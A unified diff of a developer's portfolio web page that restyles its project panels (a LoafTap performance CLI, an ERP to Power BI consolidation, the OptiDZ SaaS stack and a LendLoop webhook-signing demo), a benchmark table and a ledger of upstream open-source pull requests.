+                  <a class="btn btn-sm" href="./case-studies.html#loaftap-adr">Read MWU &amp; Pruner ADR</a>
+                </div>
               </div>
-            </div>
 
-            <div class="terminal-box">
-              <div class="terminal-bar">
-                <span>loaftap quarantine (Chromium 158 fixture)</span>
-                <button type="button" class="copy-cmd-btn" data-copy="go install github.com/imadeddinedz/loaftap/cmd/loaftap@latest">Copy Install Cmd</button>
-              </div>
-              <pre class="terminal-pre" tabindex="0" role="region" aria-label="LoafTap quarantine CLI output specimen" translate="no"><span class="tok-key">loaftap v0.1.0</span>  Viewport: 1280x800 | Chrome/158
+              <div class="terminal-box">
+                <div class="terminal-bar">
+                  <span id="loaf-term-title">loaftap quarantine (Chromium 158 fixture)</span>
+                  <button type="button" class="copy-cmd-btn" data-copy="go install github.com/imadeddinedz/loaftap/cmd/loaftap@latest">Copy Install Cmd</button>
+                </div>
+                <pre class="terminal-pre" id="loaf-term-pre" tabindex="0" role="region" aria-label="LoafTap Chromium CDP output" translate="no"><span class="tok-key">loaftap v1.0</span>  Viewport: 1280x800 | Chrome/158
   TTFB / FCP / LCP : 1.4ms / 240.0ms / 240.0ms
   CLS / LoAF Stalls: 0.000 / 2 frames (88.0ms block)
 
-<span class="tok-key">Top Long Animation Frame</span>
+<span class="tok-key">Top Long Animation Frame Attribution</span>
   #1 @686.0ms dur=99.2ms blocking=46.2ms
      <span class="tok-warn">[1p]</span> BUTTON#checkout-btn.onclick
      src/components/CartDrawer.ts:42:2 openCartDrawer
 
-<span class="tok-key">3P Quarantine Scorecard (HAR-Pinned)</span>
-  1P-Only Block : 61.0ms | 1P+3P: 88.0ms (+27.0ms)
-  Dead CSS Diff : <span class="tok-pass">3,865 B removed</span> (30 rules)
-  Layout Check  : <span class="tok-pass">VERIFIED</span> (maxBoxDelta=0.00px)</pre>
+<span class="tok-key">HAR-Pinned 3P Quarantine Delta</span>
+  1P-Only : 61.0ms | 1P+3P : 88.0ms (<span class="tok-warn">+27.0ms</span>)</pre>
+              </div>
             </div>
           </div>
-        </div>
 
-        <!-- PANEL 3: ERP + OPTIDZ -->
-        <div class="panel-frame" role="tabpanel" id="panel-erp" aria-labelledby="tab-erp" hidden>
-          <div class="panel-grid">
-            <div>
-              <h3 class="panel-heading">Multi-Wilaya Legacy ERP → Power BI &amp; OptiDZ Architecture</h3>
-              <p class="panel-desc">
-                Production data engineering unifying separate regional commercial ERP databases into automated reporting models, paired with the architecture behind OptiDZ (<span class="mono">optidz.com</span>).
-              </p>
+          <!-- PANEL 3: ERP + OPTIDZ NODE INSPECTOR -->
+          <div class="sim-panel" role="tabpanel" id="panel-erp" aria-labelledby="tab-erp" hidden>
+            <div class="sim-grid">
+              <div>
+                <h3 class="sim-title">Multi-Branch Legacy ERP → Power BI &amp; OptiDZ</h3>
+                <p class="sim-copy">Click any database node below to inspect how heterogeneous regional ERP exports and OptiDZ schema extraction map into clean unified analytics.</p>
 
-              <svg class="svg-diagram" viewBox="0 0 640 164" role="img" aria-label="Architecture diagram showing 3 wilaya showroom ERP databases and wholesale depot ERP consolidating into normalized schema and Power BI reporting">
-                <rect x="18" y="20" width="150" height="32" rx="5" fill="#131E30" stroke="#64748B"/>
-                <text x="93" y="40" fill="#E2E8F0" font-family="IBM Plex Sans, sans-serif" font-size="11" text-anchor="middle">Chlef · Médéa · Relizane</text>
+                <div class="scenario-bar" role="group" aria-label="Production ERP database sources">
+                  <button type="button" class="chip-btn erp-node" data-erp="chlef" aria-pressed="true">Chlef Showroom ERP</button>
+                  <button type="button" class="chip-btn erp-node" data-erp="medea" aria-pressed="false">Médéa Showroom ERP</button>
+                  <button type="button" class="chip-btn erp-node" data-erp="relizane" aria-pressed="false">Relizane Showroom ERP</button>
+                  <button type="button" class="chip-btn erp-node" data-erp="depot" aria-pressed="false">Wholesale Depot ERP</button>
+                  <button type="button" class="chip-btn erp-node" data-erp="optidz" aria-pressed="false">OptiDZ SaaS Engine</button>
+                </div>
 
-                <rect x="18" y="64" width="150" height="32" rx="5" fill="#131E30" stroke="#64748B"/>
-                <text x="93" y="84" fill="#E2E8F0" font-family="IBM Plex Sans, sans-serif" font-size="11" text-anchor="middle">Wholesale Depot ERP</text>
+                <div class="meter-card" aria-live="polite">
+                  <div class="meter-head">
+                    <span id="erp-node-title">Chlef Showroom ERP → Power BI</span>
+                    <span class="mono" style="color:var(--emerald-ink);">Production Active</span>
+                  </div>
+                  <p id="erp-node-summary" style="margin:0; font-size:0.875rem; color:var(--ink-secondary);">
+                    Normalized legacy showroom SKU/ledger keys and scheduled cross-branch reconciliation alongside Médéa and Relizane inside a single Power BI semantic model.
+                  </p>
+                </div>
 
-                <path d="M168 36 L216 58 M168 80 L216 58" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="214,54 222,58 214,62" fill="#60A5FA"/>
-                <rect x="222" y="30" width="194" height="56" rx="6" fill="#131E30" stroke="#10B981" stroke-width="1.5"/>
-                <text x="319" y="52" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Schema Mapping &amp; ETL</text>
-                <text x="319" y="70" fill="#6EE7B7" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Cross-Branch Key Alignment</text>
-
-                <path d="M416 58 L454 58" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="452,54 460,58 452,62" fill="#60A5FA"/>
-                <rect x="460" y="30" width="162" height="56" rx="6" fill="#131E30" stroke="#3B82F6" stroke-width="1.5"/>
-                <text x="541" y="52" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Unified Power BI</text>
-                <text x="541" y="70" fill="#9FB1C8" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Sales · Stock · Margin</text>
-
-                <rect x="18" y="106" width="604" height="40" rx="6" fill="#0F1725" stroke="#263449"/>
-                <text x="320" y="130" fill="#93C5FD" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">OptiDZ Stack: Electron Agent -&gt; Node/Express/Prisma/Postgres -&gt; Next.js 14 + Bedrock</text>
-              </svg>
-
-              <ul class="spec-list">
-                <li><strong>3-Wilaya Showroom Model:</strong> Reconciled Chlef, Médéa, and Relizane ERP exports into one unified schema, eliminating manual daily spreadsheet consolidation.</li>
-                <li><strong>Wholesale Depot Direct Feed:</strong> Wired a distribution depot’s legacy database straight into Power BI operational dashboards.</li>
-                <li><strong>OptiDZ Founder Build (~90% Ready):</strong> Built Electron DB bridge, relational schema detector, Next.js 14 UI, AWS Bedrock assistant, and Terraform IaC prior to AWS account loss.</li>
-              </ul>
-
-              <div class="panel-actions">
-                <a class="btn-console btn-console-primary" href="#production-systems">Read Production Case Studies</a>
+                <div class="cta-row">
+                  <a class="btn btn-primary btn-sm" href="./case-studies.html#erp-bi-adr">Read Production Case Study</a>
+                </div>
               </div>
-            </div>
 
-            <div class="terminal-box">
-              <div class="terminal-bar">
-                <span>OptiDZ + 3-Wilaya Pipeline Scope</span>
-                <span class="mono">Production &amp; Private Build</span>
+              <div class="terminal-box">
+                <div class="terminal-bar">
+                  <span id="erp-term-title">Node Mapping: Chlef → Power BI</span>
+                  <span class="mono">Algerian ERPs</span>
+                </div>
+                <pre class="terminal-pre" id="erp-term-pre" tabindex="0" role="region" aria-label="ERP pipeline schema inspection" translate="no"><span class="tok-key">SOURCE</span>   : Chlef Showroom Legacy ERP Database
+<span class="tok-key">JOINED</span>   : Médéa ERP + Relizane ERP (3 Wilayas)
+<span class="tok-key">TARGET</span>   : Unified Power BI Multi-Branch Model
+
+<span class="tok-pass">✓</span> Automated daily branch sales &amp; inventory sync
+<span class="tok-pass">✓</span> Harmonized incompatible legacy table schemas
+<span class="tok-pass">✓</span> Eliminated manual staff CSV consolidation</pre>
               </div>
-              <pre class="terminal-pre" tabindex="0" role="region" aria-label="OptiDZ and 3-Wilaya pipeline specification" translate="no"><span class="tok-key">1. Production ERP Consolidation</span>
-   Sources  : 3 showroom ERPs (Chlef, Médéa, Relizane)
-            + 1 wholesale distribution depot ERP
-   Outcome  : Unified Power BI semantic model;
-              automated inventory &amp; daily reconciliation
-
-<span class="tok-key">2. OptiDZ (optidz.com · private repo)</span>
-   Status   : ~90% launch-ready before AWS account loss
-   Ingest   : Electron desktop local database connector
-   Backend  : Node.js, Express, Prisma, PostgreSQL
-   AI Layer : AWS Bedrock business-aware assistant
-   Frontend : Next.js 14 + TypeScript executive UI</pre>
             </div>
           </div>
-        </div>
 
-        <!-- PANEL 4: LENDLOOP -->
-        <div class="panel-frame" role="tabpanel" id="panel-lendloop" aria-labelledby="tab-lendloop" hidden>
-          <div class="panel-grid">
-            <div>
-              <h3 class="panel-heading">LendLoop — Privacy-First Full-Stack Platform + n8n Workflows</h3>
-              <p class="panel-desc">
-                Neighborhood tool-lending application built with Next.js 15 App Router, Clerk JWT auth, Convex mutations, Tailwind v4, and self-hosted n8n + Postgres automation with strict PII boundaries.
-              </p>
+          <!-- PANEL 4: LENDLOOP HMAC GUARD -->
+          <div class="sim-panel" role="tabpanel" id="panel-lendloop" aria-labelledby="tab-lendloop" hidden>
+            <div class="sim-grid">
+              <div>
+                <h3 class="sim-title">LendLoop — Privacy Projection &amp; Bidirectional HMAC-SHA256</h3>
+                <p class="sim-copy">Inspect enforced Convex &amp; self-hosted n8n webhook contracts verified across 20 Vitest specs.</p>
 
-              <svg class="svg-diagram" viewBox="0 0 640 164" role="img" aria-label="LendLoop architecture showing public stripped projection, Clerk-authenticated Convex RBAC mutations, and HMAC-SHA256 signed n8n workflows">
-                <rect x="18" y="24" width="164" height="50" rx="6" fill="#131E30" stroke="#3B82F6" stroke-width="1.5"/>
-                <text x="100" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Next.js 15 + Clerk</text>
-                <text x="100" y="63" fill="#9FB1C8" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Public Strip · Authed UI</text>
+                <div class="scenario-bar" role="group" aria-label="LendLoop security verification scenarios">
+                  <button type="button" class="chip-btn lend-preset" data-lend="valid" aria-pressed="true">Valid Webhook (+12s skew)</button>
+                  <button type="button" class="chip-btn lend-preset" data-lend="replay" aria-pressed="false">Expired Replay (+340s)</button>
+                  <button type="button" class="chip-btn lend-preset" data-lend="public" aria-pressed="false">Public Catalog Strip</button>
+                </div>
 
-                <path d="M182 49 L220 49" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="218,45 226,49 218,53" fill="#60A5FA"/>
-                <rect x="226" y="24" width="186" height="50" rx="6" fill="#131E30" stroke="#10B981" stroke-width="1.5"/>
-                <text x="319" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Convex RBAC + Overlap</text>
-                <text x="319" y="63" fill="#6EE7B7" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Server-Side State Guard</text>
+                <div class="meter-card" aria-live="polite">
+                  <div class="meter-head">
+                    <span>Verification Result</span>
+                    <span class="mono" id="lend-score-label" style="color:var(--emerald-ink);">HTTP 200 · Accepted</span>
+                  </div>
+                  <p id="lend-desc" style="margin:0; font-size:0.875rem; color:var(--ink-secondary);">
+                    Constant-time HMAC-SHA256 match inside 300s clock-skew budget; recipient identity masked as opaque SHA-256 reference.
+                  </p>
+                </div>
 
-                <path d="M412 49 L450 49" stroke="#60A5FA" stroke-width="1.6"/>
-                <polygon points="448,45 456,49 448,53" fill="#60A5FA"/>
-                <rect x="456" y="24" width="166" height="50" rx="6" fill="#131E30" stroke="#3B82F6" stroke-width="1.5"/>
-                <text x="539" y="46" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">n8n + Postgres</text>
-                <text x="539" y="63" fill="#9FB1C8" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">HMAC-SHA256 · Watchdog</text>
-
-                <rect x="18" y="96" width="604" height="44" rx="6" fill="#0F1725" stroke="#263449"/>
-                <text x="320" y="122" fill="#6EE7B7" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Verified: 20/20 Vitest specs passing (domain · hmac · workflows) · 300s replay guard</text>
-              </svg>
-
-              <ul class="spec-list">
-                <li><strong>Zero Public PII Leak:</strong> <span class="mono" translate="no">sanitizePublicTool</span> projects only <span class="mono">{_id, name, category, status}</span> unauthenticated, stripping owner and borrower metadata server-side.</li>
-                <li><strong>Bidirectional Signed Automation:</strong> Constant-time HMAC-SHA256 headers with <span class="mono">300s</span> replay tolerance and <span class="mono">usr_&lt;hex12&gt;</span> opaque recipient references.</li>
-                <li><strong>Idempotent Reminders &amp; Watchdog:</strong> Deterministic <span class="mono">overdue:&lt;loanId&gt;:&lt;YYYY-MM-DD&gt;</span> keys + global n8n error trigger with token redaction.</li>
-              </ul>
-
-              <div class="panel-actions">
-                <a class="btn-console btn-console-primary" href="https://github.com/imadeddinedz/lendloop">Inspect Repository</a>
+                <div class="cta-row">
+                  <a class="btn btn-primary btn-sm" href="https://github.com/imadeddinedz/lendloop">Inspect LendLoop Repo</a>
+                  <a class="btn btn-sm" href="./case-studies.html#lendloop-adr">Read Security ADR</a>
+                </div>
               </div>
-            </div>
 
-            <div class="terminal-box">
-              <div class="terminal-bar">
-                <span>npx vitest run (LendLoop Security Suite)</span>
-                <button type="button" class="copy-cmd-btn" data-copy="npm test">Copy Test Cmd</button>
+              <div class="terminal-box">
+                <div class="terminal-bar">
+                  <span id="lend-term-title">POST /n8n/loan-receipt (20/20 Vitest)</span>
+                  <button type="button" class="copy-cmd-btn" data-copy="npm test">Copy Test Cmd</button>
+                </div>
+                <pre class="terminal-pre" id="lend-term-pre" tabindex="0" role="region" aria-label="LendLoop HMAC security check output" translate="no"><span class="tok-key">Headers Verified:</span>
+  X-LendLoop-Timestamp : 1796587400 (Δ = 12s &lt;= 300s)
+  X-LendLoop-Signature : sha256=e91f...84a2 (<span class="tok-pass">constTimeEq: true</span>)
+
+<span class="tok-key">PII-Minimized Payload:</span>
+{
+  "event": "loan_approved",
+  "recipientRef": "<span class="tok-pass">usr_8f4a21c9b0e3</span>",
+  "idempotencyKey": "req_01j:approved"
+}</pre>
               </div>
-              <pre class="terminal-pre" tabindex="0" role="region" aria-label="LendLoop Vitest test output specimen" translate="no"><span class="tok-key">RUN v3.2.7</span> lendloop
-
-<span class="tok-pass">✓</span> tests/workflows.test.ts (4 tests)
-<span class="tok-pass">✓</span> tests/hmac.test.ts      (7 tests)
-<span class="tok-pass">✓</span> tests/domain.test.ts    (9 tests)
-
-Test Files : <span class="tok-pass">3 passed (3)</span>
-Tests      : <span class="tok-pass">20 passed (20)</span>
-
-Enforced Contracts:
-  - Constant-time HMAC-SHA256 (300s clock skew)
-  - Inclusive date-overlap &amp; self-borrow guard
-  - Opaque usr_&lt;sha256&gt; outbound webhook IDs</pre>
             </div>
           </div>
-        </div>
+        </section>
       </div>
     </section>
 
-    <section id="production-systems" class="section" aria-labelledby="prod-heading">
+    <!-- Asymmetric Spotlight Bento Architecture -->
+    <section id="bento-systems" class="section" aria-labelledby="bento-heading">
       <div class="container">
         <div class="section-head">
           <div>
-            <h2 id="prod-heading" class="section-title">Production Data &amp; Founder Systems</h2>
-            <p class="section-lead">
-              Delivered ERP-to-BI reporting infrastructure and SaaS schema engineering before focusing on developer tooling.
-            </p>
+            <h2 id="bento-heading" class="section-title">Systems &amp; Production Data Architecture</h2>
+            <p class="section-lead">Commercial ERP consolidation in production alongside pure-Go and full-stack open-source tooling.</p>
           </div>
+          <a class="btn btn-sm" href="./case-studies.html">View All Case Studies</a>
         </div>
 
-        <div class="case-grid">
-          <article class="case-card">
-            <div>
-              <span class="case-kicker">Production Deployment · Chlef, Médéa &amp; Relizane</span>
-              <h3 class="case-title">Multi-Branch Legacy ERP → Power BI Consolidation</h3>
-              <p class="case-body">
-                Multi-site regional teams often drown in incompatible legacy ERP exports, copying branch sales and stock tables manually every week. I consolidated four operational databases into clean Power BI models so managers query live cross-branch totals directly.
-              </p>
-              <ul class="case-list">
-                <li><strong>3-Wilaya Showroom Pipeline:</strong> Joined <strong>3 distinct legacy ERP databases</strong> across Chlef, Médéa, and Relizane showrooms into a single unified Power BI reporting model.</li>
-                <li><strong>Wholesale Distribution Depot ERP:</strong> Connected a wholesale distribution depot’s legacy database directly to Power BI for end-to-end daily stock and sales visibility.</li>
-                <li><strong>Operational Impact:</strong> Automated daily reconciliation cycles and removed manual staff CSV merges.</li>
-              </ul>
-            </div>
-            <div class="case-meta-bar">
-              <span>SQL</span>
-              <span>Power BI Modeling</span>
-              <span>Multi-DB Reconciliation</span>
-              <span>Production</span>
+        <div class="bento-grid">
+          <!-- Wide Card: ERP Consolidation -->
+          <article class="plate spotlight-card bento-7">
+            <span class="bento-kicker">PRODUCTION DATA · CHLEF, MÉDÉA &amp; RELIZANE</span>
+            <h3 class="bento-title">Multi-Branch Legacy ERP → Power BI</h3>
+            <p class="bento-copy">
+              Unified <strong>3 separate showroom ERP databases</strong> across 3 Algerian wilayas plus a <strong>wholesale distribution depot ERP</strong> into a single normalized Power BI reporting model—automating daily stock and margin reconciliation end-to-end.
+            </p>
+            <svg class="sim-svg" viewBox="0 0 600 138" role="img" aria-label="Schema flow from four legacy ERP sources across Chlef, Medea, Relizane, and a Wholesale Depot into one unified Power BI reporting model">
+              <rect x="14" y="18" width="142" height="28" rx="5" fill="#111725" stroke="#475569"/>
+              <text x="85" y="36" fill="#E2E8F0" font-family="IBM Plex Sans, sans-serif" font-size="11" text-anchor="middle">Chlef Showroom</text>
+
+              <rect x="14" y="54" width="142" height="28" rx="5" fill="#111725" stroke="#475569"/>
+              <text x="85" y="72" fill="#E2E8F0" font-family="IBM Plex Sans, sans-serif" font-size="11" text-anchor="middle">Médéa + Relizane</text>
+
+              <rect x="14" y="90" width="142" height="28" rx="5" fill="#111725" stroke="#475569"/>
+              <text x="85" y="108" fill="#E2E8F0" font-family="IBM Plex Sans, sans-serif" font-size="11" text-anchor="middle">Wholesale Depot ERP</text>
+
+              <path d="M156 32 L212 68 M156 68 L212 68 M156 104 L212 68" stroke="#60A5FA" stroke-width="1.5"/>
+              <rect x="214" y="34" width="174" height="68" rx="7" fill="#111725" stroke="#34D399" stroke-width="1.5"/>
+              <text x="301" y="62" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Key Reconciliation</text>
+              <text x="301" y="80" fill="#6EE7B7" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Star Schema + ETL</text>
+
+              <path d="M388 68 L428 68" stroke="#60A5FA" stroke-width="1.5"/>
+              <polygon points="426,64 434,68 426,72" fill="#60A5FA"/>
+              <rect x="436" y="34" width="150" height="68" rx="7" fill="#111725" stroke="#3B82F6" stroke-width="1.5"/>
+              <text x="511" y="62" fill="#FFFFFF" font-family="IBM Plex Sans, sans-serif" font-size="12" font-weight="600" text-anchor="middle">Unified Power BI</text>
+              <text x="511" y="80" fill="#93C5FD" font-family="JetBrains Mono, monospace" font-size="10" text-anchor="middle">Daily Automated Sync</text>
+            </svg>
+            <div class="bento-chips">
+              <span class="tag-pill">3 Wilayas Joined</span>
+              <span class="tag-pill">Depot Inventory Feed</span>
+              <span class="tag-pill">Zero Manual CSVs</span>
             </div>
           </article>
 
-          <article class="case-card">
-            <div>
-              <span class="case-kicker">Founder Build · optidz.com (Private Repo)</span>
-              <h3 class="case-title">OptiDZ — ERP Auto-Discovery &amp; Business AI SaaS</h3>
-              <p class="case-body">
-                Derived directly from working inside legacy ERP pain points: built an automated schema-discovery and normalization SaaS reaching <strong>~90% launch readiness</strong> before losing access to the original AWS account.
-              </p>
-              <ul class="case-list">
-                <li><strong>Local Database Bridge:</strong> Packaged an <span translate="no">Electron</span> connector to extract schemas cleanly from on-premise SME databases.</li>
-                <li><strong>Normalization &amp; Analytics Backend:</strong> Designed schema detection and cleaning workflows on <span translate="no">Node.js, Express, Prisma, and PostgreSQL</span> feeding a <span translate="no">Next.js 14 / TypeScript</span> UI.</li>
-                <li><strong>Business AI &amp; Infra:</strong> Integrated <span translate="no">AWS Bedrock</span> contextual querying over normalized company tables, provisioned with <span translate="no">Terraform</span>.</li>
-              </ul>
+          <!-- OptiDZ Stack -->
+          <article class="plate spotlight-card bento-5">
+            <span class="bento-kicker">FOUNDER BUILD · OPTIDZ.COM (PRIVATE REPO)</span>
+            <h3 class="bento-title">OptiDZ ERP Intelligence SaaS</h3>
+            <p class="bento-copy">
+              Engineered <strong>~90% launch-ready</strong> before AWS account loss: bridges local SME ERP databases into normalized PostgreSQL analytics and an AI business analyst.
+            </p>
+            <div class="layer-stack">
+              <div class="stack-row"><strong>Desktop DB Connector</strong><span>Electron · Local Extract</span></div>
+              <div class="stack-row"><strong>Schema Auto-Discovery</strong><span>Express · Prisma · PG</span></div>
+              <div class="stack-row"><strong>Executive Analytics UI</strong><span>Next.js 14 · TypeScript</span></div>
+              <div class="stack-row"><strong>AI Assistant &amp; IaC</strong><span>AWS Bedrock · Terraform</span></div>
             </div>
-            <div class="case-meta-bar">
-              <span>Next.js 14</span>
-              <span>Prisma / PostgreSQL</span>
-              <span>AWS Bedrock</span>
-              <span>Electron · Terraform</span>
+          </article>
+
+          <!-- Live Timezone Overlap Dial -->
+          <article class="plate spotlight-card bento-5">
+            <span class="bento-kicker">REMOTE SYNC · CHLEF, ALGERIA</span>
+            <h3 class="bento-title">CET Full-Day &amp; US East Overlap</h3>
+            <p class="bento-copy">
+              Centered in <span class="mono" translate="no">UTC+1</span>—zero relocation latency for European teams and a reliable 6-hour live pairing window with US Eastern mornings.
+            </p>
+            <div style="margin-top:16px; display:grid; gap:10px;">
+              <div>
+                <div style="display:flex; justify-content:space-between; font-size:0.82rem; margin-bottom:5px;">
+                  <strong style="color:var(--ink-primary);">EU / CET Core (09:00–17:00)</strong>
+                  <span class="mono" style="color:var(--accent-text);">8h Overlap</span>
+                </div>
+                <div class="overlap-track" role="img" aria-label="Full 8-hour overlap with EU CET daytime hours">
+                  <div class="overlap-eu"></div>
+                  <div class="overlap-needle" id="needle-eu"></div>
+                </div>
+              </div>
+              <div>
+                <div style="display:flex; justify-content:space-between; font-size:0.82rem; margin-bottom:5px;">
+                  <strong style="color:var(--ink-primary);">US East Window (14:00–20:00 UTC+1)</strong>
+                  <span class="mono" style="color:var(--emerald);">6h Overlap</span>
+                </div>
+                <div class="overlap-track" role="img" aria-label="6-hour daily live overlap with US East mornings">
+                  <div class="overlap-us"></div>
+                  <div class="overlap-needle" id="needle-us"></div>
+                </div>
+              </div>
+              <div class="mono" id="overlap-state" style="font-size:0.8rem; color:var(--ink-muted); margin-top:4px;">Checking live Algiers overlap…</div>
             </div>
+          </article>
+
+          <!-- Shipped Benchmarks Plate -->
+          <article class="plate spotlight-card bento-7">
+            <span class="bento-kicker">VERIFIED BENCHMARKS · OWN REPOSITORIES</span>
+            <h3 class="bento-title">Measured Output Across Shipped Systems</h3>
+            <table class="bench-table">
+              <thead>
+                <tr>
+                  <th scope="col">Project</th>
+                  <th scope="col">Runtime / Stack</th>
+                  <th scope="col">Verified Proof</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong><a href="https://github.com/imadeddinedz/wirevcr">WireVCR v0.1.0</a></strong></td>
+                  <td class="mono">Go + js/wasm</td>
+                  <td>18/18 pkgs · 100% P/R (30 vectors) · 92.0 µs analyze</td>
+                </tr>
+                <tr>
+                  <td><strong><a href="https://github.com/imadeddinedz/loaftap">LoafTap v0.1.0</a></strong></td>
+                  <td class="mono">Go + Raw CDP</td>
+                  <td>0.00% A/A FPR · 3,865 B pruned @ 0.00px box delta</td>
+                </tr>
+                <tr>
+                  <td><strong><a href="https://github.com/imadeddinedz/lendloop">LendLoop</a></strong></td>
+                  <td class="mono">Next 15 + Convex</td>
+                  <td>20/20 Vitest specs · HMAC 300s skew guard · RBAC</td>
+                </tr>
+                <tr>
+                  <td><strong>This Portfolio</strong></td>
+                  <td class="mono">Zero-CDN Static</td>
+                  <td>185.7 KB transfer · 0 blocking CSS · 0.000 CLS (<span class="mono">loaftap</span>)</td>
+                </tr>
+              </tbody>
+            </table>
           </article>
         </div>
       </div>
     </section>
 
+    <!-- Filterable Upstream Go PR & Tooling Ledger -->
     <section id="upstream-ledger" class="section" aria-labelledby="ledger-heading">
       <div class="container">
         <div class="section-head">
           <div>
-            <h2 id="ledger-heading" class="section-title">Open-Source Contributions &amp; Tooling Ledger</h2>
-            <p class="section-lead">
-              Verified upstream security/reliability pull requests, code reviews, and client-facing automation toolkits.
-            </p>
+            <h2 id="ledger-heading" class="section-title">Upstream Go PRs &amp; Tooling Ledger</h2>
+            <p class="section-lead">Security fixes, storage concurrency guards, parser compatibility, and MIT client automation starters.</p>
           </div>
         </div>
 
@@ -1520,157 +1515,157 @@ Enforced Contracts:
           <p id="ledger-status" class="ledger-status" role="status" aria-live="polite">Showing 11 of 11 entries</p>
         </div>
 
-        <div class="ledger" id="ledger-list">
+        <div class="plate" id="ledger-list">
           <article class="ledger-row" data-category="upstream">
-            <div class="ledger-target">
+            <div>
               <div class="ledger-repo" translate="no">dagucloud/dagu</div>
               <span class="ledger-id">PR #4694 · Security</span>
             </div>
             <div class="ledger-desc">
-              <strong>Prevented command substitution of expanded variables in <span class="mono">eval</span> fields.</strong> Hardened workflow expression evaluation so untrusted expanded values cannot trigger shell substitution.
+              <strong>Prevented command substitution of expanded variables in <span class="mono">eval</span> fields.</strong> Hardened workflow evaluation so untrusted expanded environment variables cannot trigger shell execution.
             </div>
             <div class="ledger-actions">
-              <span class="status-pill">Open PR</span>
+              <span class="badge">Open PR</span>
               <a class="ledger-link" href="https://github.com/dagucloud/dagu/pull/4694">Inspect dagu #4694</a>
             </div>
           </article>
 
           <article class="ledger-row" data-category="upstream">
-            <div class="ledger-target">
+            <div>
               <div class="ledger-repo" translate="no">dagucloud/dagu</div>
-              <span class="ledger-id">PR #4703 · Runtime Isolation</span>
+              <span class="ledger-id">PR #4703 · Isolation</span>
             </div>
             <div class="ledger-desc">
-              <strong>Bound <span class="mono">WEBHOOK_PAYLOAD_FILE</span> sharing to run context &amp; reset retry state.</strong> Fixed isolated step access to webhook payload temp copies and cleared stale evaluated step state prior to inline retries.
+              <strong>Bound <span class="mono">WEBHOOK_PAYLOAD_FILE</span> copy to run context &amp; reset retry state.</strong> Fixed isolated steps reading webhook payload temp files and cleared stale evaluated state prior to inline retries.
             </div>
             <div class="ledger-actions">
-              <span class="status-pill">Open PR</span>
+              <span class="badge">Open PR</span>
               <a class="ledger-link" href="https://github.com/dagucloud/dagu/pull/4703">Inspect dagu #4703</a>
             </div>
           </article>
 
           <article class="ledger-row" data-category="upstream">
-            <div class="ledger-target">
+            <div>
               <div class="ledger-repo" translate="no">dosco/deeporg</div>
-              <span class="ledger-id">PR #701 · Config Store</span>
+              <span class="ledger-id">PR #701 · Persistence</span>
             </div>
             <div class="ledger-desc">
-              <strong>Persisted <span class="mono">gj_config apply</span> writes and respected managed artifact stores.</strong> Fixed silent state loss when configuration updates bypass the configured persistent backend.
+              <strong>Persisted <span class="mono">gj_config apply</span> writes to store &amp; respected managed artifact stores.</strong> Resolved silent config persistence drops across managed deployment paths.
             </div>
             <div class="ledger-actions">
-              <span class="status-pill">Open PR</span>
+              <span class="badge">Open PR</span>
               <a class="ledger-link" href="https://github.com/dosco/deeporg/pull/701">Inspect deeporg #701</a>
             </div>
           </article>
 
           <article class="ledger-row" data-category="upstream">
-            <div class="ledger-target">
+            <div>
               <div class="ledger-repo" translate="no">dosco/deeporg</div>
               <span class="ledger-id">PR #702 · Concurrency CAS</span>
             </div>
             <div class="ledger-desc">
-              <strong>Added version-checked Compare-And-Swap (CAS) writes for stored configuration.</strong> Prevented concurrent admin/service mutations from silently overwriting intermediate revisions.
+              <strong>Added version-checked compare-and-swap (CAS) writes for stored configuration.</strong> Guarded concurrent updates against silent intermediate overwrites.
             </div>
             <div class="ledger-actions">
-              <span class="status-pill">Open PR</span>
+              <span class="badge">Open PR</span>
               <a class="ledger-link" href="https://github.com/dosco/deeporg/pull/702">Inspect deeporg #702</a>
             </div>
           </article>
 
           <article class="ledger-row" data-category="upstream">
-            <div class="ledger-target">
+            <div>
               <div class="ledger-repo" translate="no">kenn-io/agentsview</div>
               <span class="ledger-id">PR #3675 · Fixes #3660</span>
             </div>
             <div class="ledger-desc">
-              <strong>Decoded OpenClaw SQLite <span class="mono">schema_version 43 navigation_json</span> events.</strong> Added timestamp fallback hierarchy, UTF-16 surrogate tolerance, archived text preservation, edit-fingerprint parity, and corrupt-DB tests.
+              <strong>Decoded OpenClaw SQLite <span class="mono">schema_version 43 navigation_json</span> events.</strong> Added timestamp fallback, UTF-16 surrogate tolerance, archived text retention, and edit-fingerprinting parity.
             </div>
             <div class="ledger-actions">
-              <span class="status-pill">Open PR</span>
+              <span class="badge">Open PR</span>
               <a class="ledger-link" href="https://github.com/kenn-io/agentsview/pull/3675">Inspect agentsview #3675</a>
             </div>
           </article>
 
           <article class="ledger-row" data-category="upstream">
-            <div class="ledger-target">
+            <div>
               <div class="ledger-repo" translate="no">StaysUp/agentbus</div>
               <span class="ledger-id">PR #268 · Fixes #260</span>
             </div>
             <div class="ledger-desc">
-              <strong>Returned <span class="mono">404</span> consistently on <span class="mono">/sessions/{id}/context</span> and <span class="mono">/search</span>.</strong> Unified <span class="mono">requireSession</span> validation with regression and OpenAPI tests; contributor-approved with all CI checks passing.
+              <strong>Unified <span class="mono">404</span> session validation across context and search routes.</strong> Added regression and OpenAPI integration suites; contributor-approved with all CI checks passing.
             </div>
             <div class="ledger-actions">
